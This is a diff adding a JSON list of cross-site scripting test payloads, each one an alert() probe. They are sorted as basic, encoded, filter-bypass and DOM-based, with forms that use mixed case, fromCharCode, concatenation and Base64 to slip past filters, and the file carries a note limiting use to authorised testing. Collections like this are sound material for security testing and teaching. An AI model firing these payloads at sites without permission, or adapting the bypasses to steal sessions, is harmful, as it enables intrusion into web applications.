@@ -1,0 +1,45 @@
+{
+  "payloads": [
+    "<script>alert('XSS')</script>",
+    "<img src=x onerror=alert(1)>",
+    "<svg onload=alert(1)>",
+    "<body onload=alert(1)>",
+    "<iframe src=javascript:alert(1)>",
+    "<input onfocus=alert(1) autofocus>",
+    "<select onfocus=alert(1) autofocus>",
+    "<textarea onfocus=alert(1) autofocus>",
+    "<video><source onerror=alert(1)>",
+    "<audio src=x onerror=alert(1)>",
+    "<details open ontoggle=alert(1)>",
+    "<marquee onstart=alert(1)>",
+    "<div onmouseover=alert(1)>",
+    "<p onclick=alert(1)>Click me</p>",
+    "<a href=javascript:alert(1)>Click</a>",
+    "<form><button formaction=javascript:alert(1)>Submit</button></form>",
+    "<ScRiPt>alert('XSS')</ScRiPt>",
+    "<SCRIPT>alert('XSS')</SCRIPT>",
+    "javascript:alert(1)",
+    "JaVaScRiPt:alert(1)",
+    "\"><script>alert(1)</script>",
+    "'><script>alert(1)</script>",
+    "\"><img src=x onerror=alert(1)>",
+    "</script><script>alert(1)</script>",
+    "</script><img src=x onerror=alert(1)>",
+    "<script>eval(String.fromCharCode(97,108,101,114,116,40,49,41))</script>",
+    "<script>eval('al'+'ert(1)')</script>",
+    "<script>alert(String.fromCharCode(88,83,83))</script>",
+    "<script>eval(atob('YWxlcnQoMSk='))</script>",
+    "#<img src=x onerror=alert(1)>",
+    "#<script>alert(1)</script>",
+    "?param=<script>alert(1)</script>",
+    "#javascript:alert(1)"
+  ],
+  "categories": {
+    "basic": "Basic XSS payloads",
+    "encoded": "Encoded payloads (URL, HTML, Base64)",
+    "bypass": "Filter bypass payloads",
+    "dom": "DOM-based XSS payloads"
+  },
+  "notes": "For educational purposes only. Use only on systems you own or have permission to test."
+}
+
